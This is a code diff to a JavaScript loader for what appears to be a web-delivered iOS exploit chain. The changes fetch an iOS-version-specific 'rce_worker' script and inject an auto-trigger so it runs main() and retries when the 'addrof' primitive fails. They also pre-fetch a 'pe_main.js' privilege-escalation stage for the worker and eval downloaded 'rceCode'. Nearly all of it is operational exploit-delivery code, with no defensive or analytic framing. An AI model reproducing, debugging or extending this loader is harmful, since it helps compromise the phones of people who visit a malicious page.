@@ -22,16 +22,16 @@ function print(x, reportError = false, dumphex = false) {
     xhr.open("GET", "/log.html?" + req , false);
     xhr.send(null);
 }
+function log(msg) { print(msg); }
 function redirect()
 {
     window.location.href = "/404.html"; 
 }
-function getJS(fname,method = 'GET') 
+function getJS(fname,method = 'GET')
 {
-    try 
+    try
     {
         url = fname;
-        //(`trying to fetch ${method} from: ${url}`);
         let xhr = new XMLHttpRequest();
         xhr.open("GET", `${url}` , false);
         xhr.send(null);
@@ -79,6 +79,15 @@ else
     workerCode = getJS(`rce_worker_18.4.js?${Date.now()}`); // local version
 print("[LOADER] ios_version=" + JSON.stringify(ios_version) + " workerCode_len=" + (workerCode ? workerCode.length : 'null'));
 print("[LOADER] workerCode first 100 chars: " + (workerCode ? workerCode.substring(0, 100) : 'null'));
+// Inject host and SERVER_LOG into worker code so print() works from the start
+var host_injection = "var host = " + JSON.stringify(location.origin) + ";\nvar SERVER_LOG = " + SERVER_LOG + ";\n";
+// Replace IIFE closing with auto-trigger: call main() inside the IIFE
+workerCode = host_injection + workerCode.replace(
+    /\}\s*\)\s*\(\s*\)\s*;?\s*$/,
+    "try { print('[WORKER] auto-trigger: calling main()'); } catch(e) {}\n" +
+    "main().then(function(p_temp) { if(p_temp && !p_temp.addrof) { print('Failed rce, retrying'); main(); } });\n" +
+    "})();"
+);
 let workerBlob = new Blob([workerCode],{type:'text/javascript'});
 let workerBlobUrl = URL.createObjectURL(workerBlob);
 print("[LOADER] workerBlobUrl=" + workerBlobUrl);
@@ -87,25 +96,6 @@ print("[LOADER] workerBlobUrl=" + workerBlobUrl);
       redirect();
     }
     function main() {
-        const randomValues = new Uint32Array(32);
-        const begin = Date.now();
-        const origin = location.origin;
-        let worker = null;
-        try {
-        print("[LOADER] Worker type: " + typeof Worker + " native: " + (Worker.toString().indexOf('native') > -1));
-        let worker = null;
-        try {
-            worker = new Worker(workerBlobUrl);
-            print("[LOADER] Worker instance: " + typeof worker + " isNull: " + (worker === null));
-            worker.onerror = function(e) { print("[LOADER] Worker ERROR: " + e.message + " at " + e.filename + ":" + e.lineno); };
-            worker.onmessage = function(e) { print("[LOADER] Worker MESSAGE: " + JSON.stringify(e.data).substring(0, 200)); };
-            print("[LOADER] Worker created, onerror+onmessage set");
-        } catch(e) {
-            print("[LOADER] Worker creation FAILED: " + e);
-        }
-        } catch(e) {
-            print("[LOADER] Worker creation FAILED: " + e);
-        }
         const dlopen_workers = [];
         async function prepare_dlopen_workers() {
         for (let i = 1; i <= 2; ++i) {
@@ -195,7 +185,38 @@ print("[LOADER] workerBlobUrl=" + workerBlobUrl);
             }
         }
         }
-        worker.onmessage = message_handler;
+        const randomValues = new Uint32Array(32);
+        const begin = Date.now();
+        const origin = location.origin;
+        let worker = null;
+        try {
+        print("[LOADER] Worker type: " + typeof Worker + " native: " + (Worker.toString().indexOf('native') > -1));
+        try {
+            worker = new Worker(workerBlobUrl);
+            worker.onmessage = message_handler;
+            worker.onerror = function(e) { print("[LOADER] Worker ERROR: " + e.message + " at " + e.filename + ":" + e.lineno); };
+            print("[LOADER] Worker created, message_handler attached immediately");
+            // 预获取 pe_main.js（主页面异步 XHR，不阻塞 Worker）
+            try {
+                let peXhr = new XMLHttpRequest();
+                peXhr.open("GET", "/pe_main.js?" + Date.now(), true);
+                peXhr.onload = function() {
+                    if (peXhr.status === 200 || peXhr.status === 0) {
+                        print("[LOADER] pe_main.js pre-fetched, len=" + peXhr.responseText.length);
+                        worker.postMessage({type: 'pe_main_data', data: peXhr.responseText});
+                    } else {
+                        print("[LOADER] pe_main.js fetch failed: status=" + peXhr.status);
+                    }
+                };
+                peXhr.onerror = function() { print("[LOADER] pe_main.js fetch error"); };
+                peXhr.send();
+            } catch(peErr) { print("[LOADER] pe_main.js pre-fetch error: " + peErr); }
+        } catch(e) {
+            print("[LOADER] Worker creation FAILED: " + e);
+        }
+        } catch(e) {
+            print("[LOADER] Worker creation FAILED: " + e);
+        }
         try
         {
         let rceCode = "";
@@ -213,7 +234,7 @@ print("[LOADER] workerBlobUrl=" + workerBlobUrl);
             print("[LOADER] rceCode eval FAILED: " + e);
         }
         let desiredHost = "";
-        desiredHost = localHost;
+        desiredHost = localHost || location.origin;
             // stage1_rce is now sent in response to Worker's 'ready' message (see message_handler)
             print("[LOADER] Waiting for Worker ready signal...");
             {
